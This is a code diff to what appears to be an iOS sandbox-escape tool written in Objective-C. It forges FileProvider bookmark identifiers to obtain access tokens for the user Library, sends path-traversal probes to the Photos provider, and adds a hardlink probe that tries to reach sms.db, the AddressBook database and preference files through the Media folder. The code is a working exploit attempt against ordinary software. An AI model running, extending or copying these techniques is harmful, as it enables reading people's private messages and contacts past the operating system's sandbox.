@@ -3095,6 +3095,27 @@ static NSString *ForgeProbeLine(NSData *carrierBM, NSString *fpid, uint32_t recT
             err ?: @"refused", gConnDead ? @" [channel dead]" : @"", ProbeDirectResolve()];
 }
 
+/// One-shot `fid=` probe. A rejected id invalidates the daemon exactly like the rebuild
+/// does, so the TOC-patch retry cannot succeed; skipping it halves the crash count of a
+/// sweep and keeps the follow-up connections quick.
+static NSString *FidProbeLine(NSData *carrierBM, NSString *fpid, uint32_t recType) {
+    if (!gConn || gConnDead) hd_connect();
+    if (!gConn) return @"no connection";
+    NSString *er = nil;
+    NSData *forged = RebuildWithKey(carrierBM, 0x2070,
+                                    [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                    recType, NO, &er);
+    if (!forged) return [NSString stringWithFormat:@"rebuild failed: %@", er ?: @"?"];
+    NSString *u = nil, *err = nil;
+    NSData *sc = nil;
+    if (HDResolveBookmark(forged, &u, &sc, 4.0, &err))
+        return [NSString stringWithFormat:@"ok, token %luB, url %@",
+                (unsigned long)sc.length, u ?: @"?"];
+    usleep(250 * 1000);        // let a peer-side invalidation land
+    return [NSString stringWithFormat:@"%@%@", err ?: @"refused",
+            gConnDead ? @" [channel dead]" : @""];
+}
+
 /// One-shot report of every precondition the grant routes depend on. The UI shows
 /// these lines verbatim so a failure on a new iOS build says which step broke
 /// instead of the generic "grant failed".
@@ -3303,16 +3324,65 @@ NSDictionary *hd_diag(void) {
 
         // fid next: a Photos probe that the daemon rejects can wedge that provider, so
         // the route the grant actually needs must run before the Photos experiments.
+        // `fid=` is interpreted in the LocalStorage provider's own namespace, and st_ino
+        // is provably not it (0x2f kills the daemon). The carrier bookmark's 0x2012
+        // record is the object ID CFBookmark itself uses, so validate that namespace on
+        // our own Documents first, then ask for Library by the same ID class.
         NSString *lib = @"/private/var/mobile/Library";
-        unsigned long long ino = 0;
-        struct stat lst = {0};
-        if (lstat(lib.fileSystemRepresentation, &lst) == 0) ino = (unsigned long long)lst.st_ino;
-        else if (SupportedPath(lib)) ino = WalkInode(lib);
-        if (ino)
-            [lines addObject:[NSString stringWithFormat:@"forge LocalStorage fid=0x%llx — %@",
-                              ino, ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.FileProvider.LocalStorage",
-                                                               @"", [NSString stringWithFormat:@"fid=%llu", ino]),
-                                                  recType)]];
+        NSString *docs = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
+        uint32_t idType = 0;
+        NSData *idRec = BMRecordFor(bm, 0x2012, &idType);
+        uint64_t docID = 0;
+        if (idRec.length >= 8) memcpy(&docID, idRec.bytes, sizeof(docID));
+        NSString *docLine = @"no 0x2012 record";
+        if (docID) {
+            docLine = FidProbeLine(bm, FPIDMake(blob, @"com.apple.FileProvider.LocalStorage",
+                                                @"", [NSString stringWithFormat:@"fid=%llu",
+                                                     (unsigned long long)docID]), recType);
+            [lines addObject:[NSString stringWithFormat:
+                @"forge LocalStorage fid=%llu (docs 0x2012, type 0x%x) — %@",
+                (unsigned long long)docID, idType, docLine]];
+        } else {
+            [lines addObject:docLine];
+        }
+        struct stat dst = {0};
+        if (lstat(docs.fileSystemRepresentation, &dst) == 0 && dst.st_ino > 0)
+            [lines addObject:[NSString stringWithFormat:
+                @"forge LocalStorage fid=%llu (docs st_ino) — %@",
+                (unsigned long long)dst.st_ino,
+                FidProbeLine(bm, FPIDMake(blob, @"com.apple.FileProvider.LocalStorage",
+                                          @"", [NSString stringWithFormat:@"fid=%llu",
+                                               (unsigned long long)dst.st_ino]), recType)]];
+
+        // Ask for Library with the object ID getattrlist reports. The Documents probes
+        // above tell us which namespace the provider accepts; a mismatch there is worth
+        // one Library attempt anyway, because provider item tables are per-path.
+        NSDictionary *libIDs = HDProbeFileID(lib);
+        if (libIDs[@"file_id"]) {
+            unsigned long long libID = [libIDs[@"file_id"] unsignedLongLongValue];
+            NSString *libLine = FidProbeLine(bm, FPIDMake(blob, @"com.apple.FileProvider.LocalStorage",
+                                                          @"", [NSString stringWithFormat:@"fid=%llu", libID]),
+                                             recType);
+            [lines addObject:[NSString stringWithFormat:
+                @"forge LocalStorage fid=%llu (Library file_id, st_ino %@) — %@",
+                libID, libIDs[@"st_ino"] ?: @"-", libLine]];
+            if ([libLine hasPrefix:@"ok,"]) {
+                for (NSString *sub in @[@"Preferences", @"SMS", @"Mobile Documents"]) {
+                    NSString *p = [lib stringByAppendingPathComponent:sub];
+                    NSDictionary *ids = HDProbeFileID(p);
+                    if (!ids[@"file_id"]) continue;
+                    unsigned long long sid = [ids[@"file_id"] unsignedLongLongValue];
+                    [lines addObject:[NSString stringWithFormat:
+                        @"forge LocalStorage fid=%llu (Library/%@) — %@", sid, sub,
+                        FidProbeLine(bm, FPIDMake(blob, @"com.apple.FileProvider.LocalStorage",
+                                                  @"", [NSString stringWithFormat:@"fid=%llu", sid]),
+                                     recType)]];
+                }
+            }
+        } else {
+            [lines addObject:[NSString stringWithFormat:@"Library file_id unavailable — errno %@",
+                              libIDs[@"file_id_errno"] ?: @"-"]];
+        }
 
         if (cprov.length && citem.length)
             [lines addObject:[NSString stringWithFormat:@"forge provider-only — %@",
@@ -3321,15 +3391,8 @@ NSDictionary *hd_diag(void) {
         [lines addObject:[NSString stringWithFormat:@"forge photos Media — %@",
                           ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
                                                        @"", @"../../../../../Media"), recType)]];
-        // The home root is the one target that would make Library reachable transitively.
-        [lines addObject:[NSString stringWithFormat:@"forge photos home — %@",
-                          ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
-                                                       @"", @"../../../../.."), recType)]];
-        // Anchored on an allowed root: tests whether the provider checks the prefix
-        // before it normalizes, rather than the resolved path.
-        [lines addObject:[NSString stringWithFormat:@"forge photos Library via Media — %@",
-                          ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
-                                                       @"", @"../../../../../Media/../Library"), recType)]];
+        // Home and Library-via-Media were answered on 15.8.4: both kill the provider, so
+        // they are not repeated here.
     }
 
     NSDictionary *grant = hd_grant(@"/private/var/mobile/Library/Mobile Documents");
@@ -3359,8 +3422,7 @@ NSDictionary *hd_diag(void) {
                              @"/private/var/mobile/Library",
                              @"/private/var/mobile/Containers/Data/Application",
                              @"/private/var/containers",
-                             @"/private/var/containers/Bundle/Application",
-                             @"/private/var/mobile"]) {
+                             @"/private/var/containers/Bundle/Application"]) {
         NSDictionary *g = hd_grant(root);
         NSDictionary *st = hd_status(root);
         [lines addObject:[NSString stringWithFormat:
@@ -3369,11 +3431,56 @@ NSDictionary *hd_diag(void) {
             g[@"tokenBytes"] ?: @0, g[@"stage"] ?: @"-",
             st[@"readable"], st[@"writable"], st[@"listable"], g[@"error"] ?: @"-"]];
     }
-    // If the home grant landed, Library is inside that tree and must now open.
+    // Hardlink probe. Media is read-write through the consumed Photos token, and a
+    // hardlink created inside Media names the same inode through an allowed path. If
+    // link(2) is permitted from a Library source, this reads Library files without any
+    // daemon token at all; the Documents link tells us whether the block is the token
+    // or the app sandbox itself.
+    {
+        NSArray<NSString *> *cands = @[
+            @"/private/var/mobile/Library/Preferences/.GlobalPreferences.plist",
+            @"/private/var/mobile/Library/Preferences/com.apple.springboard.plist",
+            @"/private/var/mobile/Library/SMS/sms.db",
+            @"/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb",
+        ];
+        NSString *media = @"/private/var/mobile/Media";
+        NSUInteger i = 0;
+        for (NSString *src in cands) {
+            NSString *dst = [media stringByAppendingPathComponent:
+                             [NSString stringWithFormat:@"hdlink%lu", (unsigned long)i++]];
+            unlink(dst.fileSystemRepresentation);
+            errno = 0;
+            int r = link(src.fileSystemRepresentation, dst.fileSystemRepresentation);
+            int e = errno;
+            if (r == 0) {
+                NSData *d = [NSData dataWithContentsOfFile:dst options:0 error:NULL];
+                [lines addObject:[NSString stringWithFormat:
+                    @"hardlink %@ → Media ok, read %lu B", src, (unsigned long)d.length]];
+                unlink(dst.fileSystemRepresentation);
+            } else {
+                [lines addObject:[NSString stringWithFormat:
+                    @"hardlink %@ failed errno=%d (%s)", src, e, strerror(e)]];
+            }
+        }
+        NSString *docDst = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents/hdlink"];
+        unlink(docDst.fileSystemRepresentation);
+        errno = 0;
+        int r = link(cands.firstObject.fileSystemRepresentation, docDst.fileSystemRepresentation);
+        int e = errno;
+        [lines addObject:[NSString stringWithFormat:@"hardlink .GlobalPreferences → Documents %@ (errno=%d)",
+                          r == 0 ? @"ok" : @"failed", e]];
+        if (r == 0) {
+            NSData *d = [NSData dataWithContentsOfFile:docDst options:0 error:NULL];
+            [lines addObject:[NSString stringWithFormat:@"hardlink Documents read %lu B",
+                              (unsigned long)d.length]];
+            unlink(docDst.fileSystemRepresentation);
+        }
+    }
+    // Closing check: whatever the routes above achieved, is Library inside it yet?
     {
         NSDictionary *st = hd_status(@"/private/var/mobile/Library");
         [lines addObject:[NSString stringWithFormat:
-            @"Library after home — readable=%@ writable=%@ listable=%@",
+            @"Library after grants — readable=%@ writable=%@ listable=%@",
             st[@"readable"], st[@"writable"], st[@"listable"]]];
     }
     for (NSString *line in lines) L(@"diag: %@", line);
